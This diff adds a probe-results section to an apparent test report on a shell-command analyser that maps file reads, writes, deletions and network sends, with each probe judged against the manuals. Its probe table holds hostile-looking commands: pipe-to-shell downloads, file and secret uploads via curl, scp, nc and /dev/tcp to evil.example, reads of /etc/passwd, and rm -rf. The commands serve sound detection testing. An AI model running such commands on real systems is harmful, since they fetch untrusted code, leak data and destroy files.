@@ -94,3 +94,184 @@ recorded, so a "cannot see" ask is impossible:
 * `echo hi > $F` after `F=out.txt`: recorded as `dynamic` although the value is written out in the same text.
 * the 55 contradicted table rows (section 4) give wrong events, not missing ones, so no skip either.
 * `written_paths()` returns a set even when `parser` is "reader+fallback+partial"; only "" or "failed" give None.
+
+## 3. Behaviour probes (made-up commands, `parse_shell(cmd, "/w")`)
+
+147 probes: **107 pass, 40 fail**. "pass" = the events match what the manual says the command does, or the
+Mapper records why it could not read a word (a skip reason), within the readings it claims. 14 of the 40 fails
+are re-runs of sub-helpers' contradicted rows (my sample check: all 21 helper examples I re-ran reproduced).
+
+What works (matches the manuals): wrappers with ordinary options (sudo -u/-E, nice -n, timeout -s N, env
+assignments, env -i, nohup, time, time -p, xargs plain); `bash -c` / `sh -c` / `zsh -lc` read as shell;
+`eval` read; command substitution, process substitution, subshells, `{ ..; } > f` group redirection, pipelines,
+`|&`, `&&` `;` `&`; `cd` then relative paths (also inside a subshell); all redirection forms except `<>`;
+unquoted here-document bodies have their `$( )` read, quoted ones do not (POSIX 2.7.4); a here-document given to
+`bash` or `python3 -` is read as program text; comments; `case`, `if`, `for` bodies; functions defined and called;
+a URL kept in a variable (`U=..; curl $U`, `export`, prefix assignment) and loop items for hosts; scripts written
+earlier then run (`executed` path matches the written path); `python -c` hosts and `open(..,'w')` writes;
+curl/wget `-o`/`-O FILE`/`-T`/`--data @f`/`-X POST`; scp/rsync both directions; ssh login, remote command and
+here-document; nc (connect, -z, -l), ncat, socat; git push/clone over https and `user@host:`; `git remote add`
+staged; find -exec, -delete (skip recorded), tar c/x with -C, cp/mv/ln/dd/chmod/sed -i.
+
+Limits by design (recorded rules removed for lack of a source; "uncovered", not fails): a URL given as an
+argument to a script (`python3 script.py https://arg.example/x`) is not drawn; URLs in node/ruby/php/perl inline
+text are not read (`node -e "..https://node.example.."` gives nothing; only Python text is parsed); the files of a
+remote command (ssh, docker exec) are not drawn; `find -delete` names no files.
+
+Most serious fails: placeholders `{server}` and `%s` drawn as hosts; `curl $UNSET/x` silent; variables and loop
+items never put into PATHS (only into hosts); `.` / `..` and names with spaces dropped; `curl -O`, plain `wget`
+and `wget -P` downloads write no file (download-then-run cannot match); git `ssh://`, `git://` and `host:path`
+remotes missed; `/dev/tcp/host/port` drawn as a file; option misreads that change the program (sudo -e, sh -c -e,
+env -S, doas -C, xargs -I, kubectl --context).
+
+Full table:
+
+| made-up command (cwd /w) | events yielded | verdict | why (manual) |
+|---|---|---|---|
+| `sudo -u bob nice -n 5 tee /etc/x < f` | {'progs': ['tee'], 'reads': ['/w/f'], 'writes': ['/etc/x'], 'parser': 'reader'} | pass |  |
+| `sudo -E rm -rf /tmp/zz` | {'progs': ['rm'], 'deleted': ['/tmp/zz'], 'parser': 'reader'} | pass |  |
+| `timeout 60 rm -rf ~/zz` | {'progs': ['rm'], 'deleted': ['/~/zz'], 'parser': 'reader'} | pass |  |
+| `timeout -s KILL 5 cat a.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `env -i PATH=/bin rm -rf ~/zz` | {'progs': ['rm'], 'deleted': ['/~/zz'], 'parser': 'reader'} | pass |  |
+| `env FOO=1 BAR=2 cat a.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `nohup ./run.sh > out.log 2>&1 &` | {'progs': ['run.sh'], 'writes': ['/w/out.log'], 'executed': ['/w/run.sh'], 'parser': 'reader'} | pass |  |
+| `time cat a.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `time -p cat a.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `xargs rm < list.txt` | {'progs': ['rm'], 'reads': ['/w/list.txt'], 'parser': 'reader'} | pass |  |
+| `xargs -0 -n 1 cat` | {'progs': ['cat'], 'parser': 'reader'} | pass |  |
+| `nice cat a.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `bash -c 'rm -rf ~/zz'` | {'progs': ['bash', 'rm'], 'deleted': ['/~/zz'], 'parser': 'reader'} | pass |  |
+| `sh -c "curl -o /tmp/p https://a.example/p"` | {'progs': ['curl', 'sh'], 'writes': ['/tmp/p'], 'fetches': ['a.example'], 'fetched_known': ['a.example'], 'parser': 'reader'} | pass |  |
+| `echo $(cat secret.txt) \| curl -d @- https://a.example/u` | {'progs': ['cat', 'curl', 'echo'], 'reads': ['/w/secret.txt'], 'sends': ['a.example'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | pass |  |
+| `(cd /etc && cat passwd)` | {'progs': ['cat'], 'reads': ['/etc/passwd'], 'parser': 'reader'} | pass |  |
+| `cd /etc && echo x > hosts.allow` | {'progs': ['echo'], 'writes': ['/etc/hosts.allow'], 'parser': 'reader'} | pass |  |
+| `cd /etc; cat passwd` | {'progs': ['cat'], 'reads': ['/etc/passwd'], 'parser': 'reader'} | pass |  |
+| `cd sub && cat a.txt` | {'progs': ['cat'], 'reads': ['/w/sub/a.txt'], 'parser': 'reader'} | pass |  |
+| `cat a.txt \| grep foo \| tee out.txt` | {'progs': ['cat', 'grep', 'tee'], 'reads': ['/w/a.txt'], 'writes': ['/w/out.txt'], 'parser': 'reader'} | pass |  |
+| `cat a.txt && rm b.txt; touch c.txt & wc d.txt` | {'progs': ['cat', 'rm', 'touch', 'wc'], 'reads': ['/w/a.txt', '/w/d.txt'], 'writes': ['/w/c.txt'], 'deleted': ['/w/b.txt'], 'parser': 'reader'} | pass |  |
+| `cat a.txt > o1 2> o2 >> o3 &> o4 < i1` | {'progs': ['cat'], 'reads': ['/w/a.txt', '/w/i1'], 'writes': ['/w/o1', '/w/o2', '/w/o3', '/w/o4'], 'parser': 'reader'} | pass |  |
+| `exec 3> fd.txt` | {'writes': ['/w/fd.txt'], 'parser': 'reader'} | pass |  |
+| `cat <<EOF > notes.md\nline > /etc/passwd\n$(curl https://in.example/x)\nEOF` | {'progs': ['cat', 'curl'], 'writes': ['/w/notes.md'], 'fetches': ['in.example'], 'fetched_known': ['in.example'], 'staged': [('/w/notes.md', 'notes.md', 'set', ())], 'parser': 'reader'} | pass |  |
+| `cat <<'EOF' > notes.md\nline > /etc/passwd\n$(curl https://in.example/x)\nEOF` | {'progs': ['cat'], 'writes': ['/w/notes.md'], 'staged': [('/w/notes.md', 'notes.md', 'set', ())], 'parser': 'reader'} | pass |  |
+| `python3 - <<'EOF'\nimport urllib.request\nurllib.request.urlopen('https://py.example/x')\nEOF` | {'progs': ['python3'], 'fetches': ['py.example'], 'parser': 'reader'} | pass |  |
+| `bash <<'EOF'\ncurl https://b.example/x\nEOF` | {'progs': ['bash'], 'fetches': ['b.example'], 'fetched_known': ['b.example'], 'parser': 'reader'} | pass |  |
+| `cat 'my file.txt' "a b.txt"` | {'progs': ['cat'], 'skipped': {'not_pathish': 2}, 'parser': 'reader'} | FAIL | names with a space are legal (POSIX XBD 3.170 portable set is advice; 3.267 pathname allows any byte but NUL); dropped as not_pathish |
+| `cat a.txt # rm b.txt` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `U=https://v.example/x; curl $U` | {'progs': ['curl'], 'fetches': ['v.example'], 'fetched_known': ['v.example'], 'assigned': {'U': 'v.example'}, 'parser': 'reader'} | pass |  |
+| `U=https://v.example/x curl $U` | {'progs': ['curl'], 'fetches': ['v.example'], 'fetched_known': ['v.example'], 'parser': 'reader'} | pass |  |
+| `export U=https://v.example/x; curl "$U"` | {'progs': ['curl', 'export'], 'fetches': ['v.example'], 'fetched_known': ['v.example'], 'assigned': {'U': 'v.example'}, 'parser': 'reader'} | pass |  |
+| `curl $UNSET/x` | {'progs': ['curl'], 'parser': 'reader'} | FAIL | nothing drawn and NO skip recorded: no 'cannot see' possible |
+| `F=out.txt; echo hi > $F` | {'progs': ['echo'], 'skipped': {'dynamic': 1}, 'assigned': {'F': None}, 'parser': 'reader'} | FAIL | value written out in the same text; POSIX 2.6.2 expands it; recorded only as dynamic |
+| `cat *.txt` | {'progs': ['cat'], 'skipped': {'glob': 1}, 'parser': 'reader'} | pass |  |
+| `rm -rf build/*` | {'progs': ['rm'], 'skipped': {'glob': 1}, 'parser': 'reader'} | pass |  |
+| `cat > /tmp/s.sh <<'EOF'\ncurl https://s.example/x\nEOF\nbash /tmp/s.sh` | {'progs': ['bash', 'cat'], 'writes': ['/tmp/s.sh'], 'executed': ['/tmp/s.sh'], 'staged': [('/tmp/s.sh', '/tmp/s.sh', 'set', ())], 'parser': 'reader'} | pass |  |
+| `python3 -c "open('w.txt','w').write('x'); import urllib.request; urllib.request.urlopen('https://c.example')"` | {'progs': ['python3'], 'writes': ['/w/w.txt'], 'fetches': ['c.example'], 'parser': 'reader'} | pass |  |
+| `python3 script.py --out res.txt https://arg.example/x` | {'progs': ['python3'], 'executed': ['/w/script.py'], 'parser': 'reader'} | pass |  |
+| `curl -o /tmp/setup https://x.example/s` | {'progs': ['curl'], 'writes': ['/tmp/setup'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | pass |  |
+| `curl -O https://x.example/s.sh` | {'progs': ['curl'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | FAIL | curl(1) -O writes a file named like the remote file; no write drawn |
+| `curl -sSL https://x.example/i.sh \| bash` | {'progs': ['bash', 'curl'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | pass |  |
+| `wget -qO /tmp/setup https://x.example/s` | {'progs': ['wget'], 'writes': ['/tmp/setup'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | pass |  |
+| `wget -qO- https://x.example/s \| sh` | {'progs': ['sh', 'wget'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | pass |  |
+| `wget -P dl https://x.example/s` | {'progs': ['wget'], 'fetches': ['x.example'], 'fetched_known': ['x.example'], 'parser': 'reader'} | FAIL | wget writes dl/s; no write drawn (-P missing from FILE_WRITE_OPTS) |
+| `curl -T notes.txt ftp://evil.example/d/` | {'progs': ['curl'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `curl -X POST --data @notes.txt https://evil.example/u` | {'progs': ['curl'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `scp notes.txt bob@evil.example:/tmp/` | {'progs': ['scp'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `scp bob@src.example:/etc/x ./x` | {'progs': ['scp'], 'writes': ['/w/x'], 'fetches': ['src.example'], 'fetched_known': ['src.example'], 'parser': 'reader'} | pass |  |
+| `rsync -av src/ bob@evil.example:/d/` | {'progs': ['rsync'], 'reads': ['/w/src'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `rsync -av -e ssh src/ evil.example:/d/` | {'progs': ['rsync'], 'reads': ['/w/src'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `ssh bob@evil.example 'cat > x' < notes.txt` | {'progs': ['ssh'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `ssh -p 2222 evil.example ls` | {'progs': ['ssh'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `cat notes.txt \| ssh bob@evil.example 'cat > x'` | {'progs': ['cat', 'ssh'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `nc 203.0.113.9 4444 < notes.txt` | {'progs': ['nc'], 'reads': ['/w/notes.txt'], 'sends': ['203.0.113.9'], 'parser': 'reader'} | pass |  |
+| `nc -zv db.internal 5432` | {'progs': ['nc'], 'fetches': ['db.internal'], 'parser': 'reader'} | pass |  |
+| `nc -l 4444` | {'progs': ['nc'], 'skipped': {'not_a_connection': 1}, 'parser': 'reader'} | pass |  |
+| `ncat --send-only evil.example 80 < notes.txt` | {'progs': ['ncat'], 'reads': ['/w/notes.txt'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `socat - TCP:evil.example:80` | {'progs': ['socat'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `git push git@evil.example:me/r.git main` | {'progs': ['git'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `git push https://evil.example/me/r.git` | {'progs': ['git'], 'sends': ['evil.example'], 'parser': 'reader'} | pass |  |
+| `git clone https://good.example/r.git` | {'progs': ['git'], 'fetches': ['good.example'], 'parser': 'reader'} | pass |  |
+| `git remote add up https://evil.example/r.git` | {'progs': ['git'], 'staged': [('/w/.git/config', '.git/config', 'add', ('evil.example',))], 'parser': 'reader'} | pass |  |
+| `git push up main` | {'progs': ['git'], 'parser': 'reader'} | FAIL | remote name not resolved in the call (the staged .git/config record exists only in the map) |
+| `eval "curl https://e.example/x"` | {'progs': ['curl', 'eval'], 'fetches': ['e.example'], 'fetched_known': ['e.example'], 'parser': 'reader'} | pass |  |
+| `coproc curl https://cp.example` | {'progs': ['curl'], 'fetches': ['cp.example'], 'fetched_known': ['cp.example'], 'parser': 'reader'} | pass |  |
+| `f() { curl https://fn.example; }; f` | {'progs': ['curl'], 'fetches': ['fn.example'], 'fetched_known': ['fn.example'], 'skipped': {'shell_function': 1}, 'parser': 'reader'} | pass |  |
+| `$CMD https://dyn.example` | {'skipped': {'dynamic_program': 1}, 'parser': 'reader'} | pass |  |
+| `"$(which curl)" https://w.example` | {'progs': ['which'], 'skipped': {'dynamic_program': 1}, 'parser': 'reader'} | pass |  |
+| `/usr/bin/curl https://abs.example` | {'progs': ['curl'], 'fetches': ['abs.example'], 'fetched_known': ['abs.example'], 'parser': 'reader'} | pass |  |
+| `./tool https://rel.example` | {'progs': ['tool'], 'executed': ['/w/tool'], 'fetches': ['rel.example'], 'parser': 'reader'} | pass |  |
+| `source ./env.sh` | {'progs': ['source'], 'executed': ['/w/env.sh'], 'parser': 'reader'} | pass |  |
+| `. ./env.sh` | {'progs': ['.'], 'executed': ['/w/env.sh'], 'parser': 'reader'} | pass |  |
+| `[ -f a.txt ] && cat a.txt` | {'progs': ['[', 'cat'], 'reads': ['/w/a.txt'], 'searched': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `for f in a.txt b.txt; do cat $f; done` | {'progs': ['cat'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | FAIL | loop items are written out; used for hosts only, not for paths |
+| `for h in a.example b.example; do curl https://$h/x; done` | {'progs': ['curl'], 'fetches': ['a.example', 'b.example'], 'fetched_known': ['a.example', 'b.example'], 'parser': 'reader'} | pass |  |
+| `case x in a) rm a.txt;; esac` | {'progs': ['rm'], 'deleted': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `if true; then cat a.txt; fi` | {'progs': ['cat', 'true'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `echo hi > /dev/null` | {'progs': ['echo'], 'skipped': {'device': 1}, 'parser': 'reader'} | pass |  |
+| `echo hi >\| clob.txt` | {'progs': ['echo'], 'writes': ['/w/clob.txt'], 'parser': 'reader'} | pass |  |
+| `cat a.txt 1>&2` | {'progs': ['cat'], 'reads': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `python3 -m http.server 8000` | {'progs': ['python3'], 'parser': 'reader'} | pass |  |
+| `node -e "require('https').get('https://node.example')"` | {'progs': ['node'], 'parser': 'reader'} | pass |  |
+| `npx some-pkg arg` | {'progs': ['some-pkg'], 'parser': 'reader'} | pass |  |
+| `find . -name '*.py' -exec rm {} \;` | {'progs': ['find', 'rm'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | FAIL | start point '.' dropped (is_pathish: '.' matches _NUMERIC) |
+| `find src -type f -delete` | {'progs': ['find'], 'searched': ['/w/src'], 'skipped': {'find_delete_files_not_named': 1}, 'parser': 'reader'} | pass |  |
+| `tar czf out.tgz src` | {'progs': ['tar'], 'reads': ['/w/src'], 'writes': ['/w/out.tgz'], 'parser': 'reader'} | pass |  |
+| `tar xzf in.tgz -C dest` | {'progs': ['tar'], 'reads': ['/w/in.tgz'], 'writes': ['/w/dest'], 'parser': 'reader'} | pass |  |
+| `cp a.txt b.txt` | {'progs': ['cp'], 'reads': ['/w/a.txt'], 'writes': ['/w/b.txt'], 'parser': 'reader'} | pass |  |
+| `mv a.txt b.txt` | {'progs': ['mv'], 'reads': ['/w/a.txt'], 'writes': ['/w/b.txt'], 'deleted': ['/w/a.txt'], 'parser': 'reader'} | pass |  |
+| `ln -s a.txt b.txt` | {'progs': ['ln'], 'writes': ['/w/b.txt'], 'parser': 'reader'} | pass |  |
+| `dd if=/dev/zero of=disk.img` | {'progs': ['dd'], 'reads': ['/dev/zero'], 'writes': ['/w/disk.img'], 'parser': 'reader'} | pass |  |
+| `chmod +x run.sh` | {'progs': ['chmod'], 'writes': ['/w/run.sh'], 'parser': 'reader'} | pass |  |
+| `sed -i 's/a/b/' conf.txt` | {'progs': ['sed'], 'writes': ['/w/conf.txt'], 'parser': 'reader'} | pass |  |
+| `curl https://{server}/api` | {'progs': ['curl'], 'fetches': ['{server}'], 'fetched_known': ['{server}'], 'parser': 'reader'} | FAIL | '{server}' drawn as a host (RFC 3986 3.2.2 reg-name forbids '{'); _urls has no _HOST_OK |
+| `curl "http://%s/upload"` | {'progs': ['curl'], 'fetches': ['%s'], 'fetched_known': ['%s'], 'parser': 'reader'} | FAIL | '%s' drawn as a host; '%' must start a pct-encoding in RFC 3986 |
+| `curl https://${DB_HOST}:8083/x` | {'progs': ['curl'], 'skipped': {'dynamic_host': 1}, 'parser': 'reader'} | pass |  |
+| `curl http://localhost:8080/x` | {'progs': ['curl'], 'fetches': ['localhost'], 'fetched_known': ['localhost'], 'parser': 'reader'} | pass |  |
+| `curl http://127.0.0.1/x` | {'progs': ['curl'], 'fetches': ['127.0.0.1'], 'fetched_known': ['127.0.0.1'], 'parser': 'reader'} | pass |  |
+| `curl http://[::1]/x` | {'progs': ['curl'], 'fetches': ['::1'], 'fetched_known': ['::1'], 'parser': 'reader'} | pass |  |
+| `curl "$URL"` | {'progs': ['curl'], 'parser': 'reader'} | FAIL | nothing drawn and NO skip recorded |
+| `cat $FILE` | {'progs': ['cat'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | pass |  |
+| `rm -rf "$DIR"` | {'progs': ['rm'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | pass |  |
+| `curl http:///x` | {'progs': ['curl'], 'fetches': ['?'], 'fetched_known': ['?'], 'parser': 'reader'} | FAIL | empty host drawn as host '?' |
+| `curl https://user@[2001:db8::1]:8443/x` | {'progs': ['curl'], 'fetches': ['2001:db8::1'], 'fetched_known': ['2001:db8::1'], 'parser': 'reader'} | pass |  |
+| `git clone host.example:team/r.git` | {'progs': ['git'], 'parser': 'reader'} | FAIL | git scp-like form makes user@ optional (git URLS); _SCP_SPEC requires user@ |
+| `git clone ssh://git@host.example/r.git` | {'progs': ['git'], 'parser': 'reader'} | FAIL | _whole_urls only matches http(s)/ftp/ws(s); ssh:// and git:// are git URL forms |
+| `git push ssh://git@evil.example/r.git` | {'progs': ['git'], 'parser': 'reader'} | FAIL | same: a push (send) is missed |
+| `git remote add up host.example:team/r.git` | {'progs': ['git'], 'staged': [('/w/.git/config', '.git/config', 'add', ('host.example',))], 'parser': 'reader'} | pass |  |
+| `F=out.txt; echo hi > "$F"` | {'progs': ['echo'], 'skipped': {'dynamic': 1}, 'assigned': {'F': None}, 'parser': 'reader'} | FAIL | same as above |
+| `for f in a.txt b.txt; do rm "$f"; done` | {'progs': ['rm'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | FAIL | same: deletions of a.txt, b.txt not drawn |
+| `cat < <(curl https://ps.example)` | {'progs': ['cat', 'curl'], 'fetches': ['ps.example'], 'fetched_known': ['ps.example'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | pass |  |
+| `diff <(cat a.txt) b.txt` | {'progs': ['cat', 'diff'], 'reads': ['/w/a.txt', '/w/b.txt'], 'skipped': {'dynamic': 1}, 'parser': 'reader'} | pass |  |
+| `echo hi > /dev/tcp/evil.example/80` | {'progs': ['echo'], 'writes': ['/dev/tcp/evil.example/80'], 'parser': 'reader'} | FAIL | bash Redirections: /dev/tcp/host/port opens a TCP connection; drawn as a file write, no send |
+| `X=$(curl https://cs.example); echo $X` | {'progs': ['curl', 'echo'], 'fetches': ['cs.example'], 'fetched_known': ['cs.example'], 'assigned': {'X': None}, 'parser': 'reader'} | pass |  |
+| `a=1 b=2` | {'assigned': {'a': None, 'b': None}, 'parser': 'reader'} | pass |  |
+| `sudo -e notes.txt` | {'progs': ['notes.txt'], 'parser': 'reader'} | FAIL | sudo(8) -e edits files, runs no command; Image becomes notes.txt |
+| `env -S 'rm x.txt'` | {'parser': 'reader'} | FAIL | GNU env -S splits the string and runs it; nothing drawn, no skip |
+| `sh -c -e 'rm x.txt'` | {'progs': ['-e', 'sh'], 'parser': 'reader'} | FAIL | POSIX sh: command_string is the first operand after options; reader takes the word after -c |
+| `curl --output-dir out -o f.txt https://a.example/x` | {'progs': ['curl'], 'writes': ['/w/f.txt'], 'fetches': ['a.example'], 'fetched_known': ['a.example'], 'parser': 'reader'} | FAIL | curl writes out/f.txt; reader draws ./f.txt |
+| `cat 3<> data.txt` | {'progs': ['cat'], 'reads': ['/w/data.txt'], 'skipped': {'not_pathish': 2}, 'parser': 'fallback'} | FAIL | tree-sitter reader rejects it; fallback reads '<' '>' as words; POSIX 2.7.7 opens read-write: no write drawn |
+| `find . -name x` | {'progs': ['find'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | FAIL | '.' dropped |
+| `ls .` | {'progs': ['ls'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | FAIL | '.' dropped |
+| `cp a.txt .` | {'progs': ['cp'], 'reads': ['/w/a.txt'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | FAIL | target '.' dropped |
+| `if [ -f x ]; then\n  cat <<EOF\n  y\nEOF\nfi` | {'progs': ['[', 'cat'], 'searched': ['/w/x'], 'parser': 'reader'} | pass |  |
+| `for i in $(seq 3); do echo $i; done` | {'progs': ['echo', 'seq'], 'parser': 'reader'} | pass |  |
+| `cat a.txt \|& tee b.txt` | {'progs': ['cat', 'tee'], 'reads': ['/w/a.txt'], 'writes': ['/w/b.txt'], 'parser': 'reader'} | pass |  |
+| `{ cat a.txt; rm b.txt; } > out.txt` | {'progs': ['cat', 'rm'], 'reads': ['/w/a.txt'], 'writes': ['/w/out.txt'], 'deleted': ['/w/b.txt'], 'parser': 'reader'} | pass |  |
+| `python3 x.py && node y.js && ruby z.rb` | {'progs': ['node', 'python3', 'ruby'], 'executed': ['/w/x.py', '/w/y.js', '/w/z.rb'], 'parser': 'reader'} | pass |  |
+| `perl -e 'print 1' a.txt` | {'progs': ['perl'], 'parser': 'reader'} | pass |  |
+| `bash script.sh arg1` | {'progs': ['bash'], 'executed': ['/w/script.sh'], 'parser': 'reader'} | pass |  |
+| `sh ./s.sh` | {'progs': ['sh'], 'executed': ['/w/s.sh'], 'parser': 'reader'} | pass |  |
+| `zsh -lc 'curl https://z.example'` | {'progs': ['curl', 'zsh'], 'fetches': ['z.example'], 'fetched_known': ['z.example'], 'parser': 'reader'} | pass |  |
+| `cmp -i 5 a.bin b.bin` | {'progs': ['cmp'], 'writes': ['/w/a.bin', '/w/b.bin'], 'parser': 'reader'} | FAIL | precedence bug in the sed -i test: both files drawn as written |
+| `xargs -I NAME rm NAME` | {'progs': ['rm'], 'deleted': ['/w/NAME'], 'parser': 'reader'} | FAIL | NAME is the replace string (POSIX xargs -I); drawn as deleting ./NAME |
+| `node -c app.js` | {'progs': ['node'], 'executed': ['/w/app.js'], 'parser': 'reader'} | FAIL | node -c only checks syntax; drawn as executed |
+| `ack -t perl foo lib` | {'progs': ['ack'], 'searched': ['/w/foo', '/w/lib'], 'parser': 'reader'} | FAIL | ack -t TYPE takes a value; 'perl' taken as the pattern |
+| `xh --curl post a.example/api name=x` | {'progs': ['xh'], 'sends': ['a.example'], 'parser': 'reader'} | FAIL | xh --curl prints a curl command, sends nothing; drawn as a send |
+| `rsync -av --backup-dir old src/ box.example:/d` | {'progs': ['rsync'], 'reads': ['/w/old', '/w/src'], 'sends': ['box.example'], 'parser': 'reader'} | FAIL | --backup-dir value drawn as a source sent |
+| `base64 -i in.bin -o out.txt` | {'progs': ['base64'], 'reads': ['/w/in.bin', '/w/out.txt'], 'parser': 'reader'} | FAIL | macOS base64 -o writes; drawn as read (dialect) |
+| `deno app.ts` | {'progs': ['deno'], 'skipped': {'subcommand_not_script': 1}, 'parser': 'reader'} | FAIL | deno: the run subcommand is optional; skipped |
+| `pwsh -file script.ps1` | {'progs': ['pwsh'], 'executed': ['/w/ile', '/w/script.ps1'], 'parser': 'reader'} | FAIL | pwsh parameters are case-insensitive; '/w/ile' drawn as executed |
+| `unset -f build` | {'progs': ['unset'], 'assigned': {'build': None}, 'parser': 'reader'} | FAIL | -f names a function; recorded as a variable unset |
+| `sort --out out.txt in.txt` | {'progs': ['sort'], 'reads': ['/w/in.txt', '/w/out.txt'], 'parser': 'reader'} | FAIL | glibc allows unique abbreviations; out.txt drawn as read |
+| `xxd -len 16 in.bin` | {'progs': ['xxd'], 'writes': ['/w/in.bin'], 'skipped': {'not_pathish': 1}, 'parser': 'reader'} | FAIL | single-dash long option split; input drawn as written |
+| `doas -C /etc/doas.conf rm x.txt` | {'progs': ['rm'], 'deleted': ['/w/x.txt'], 'parser': 'reader'} | FAIL | doas -C: 'No command is executed'; drawn as deleting x.txt |
+| `kubectl --context prod apply -f app.yaml` | {'progs': ['kubectl'], 'parser': 'reader'} | FAIL | 'prod' taken as the sub-command; nothing drawn |
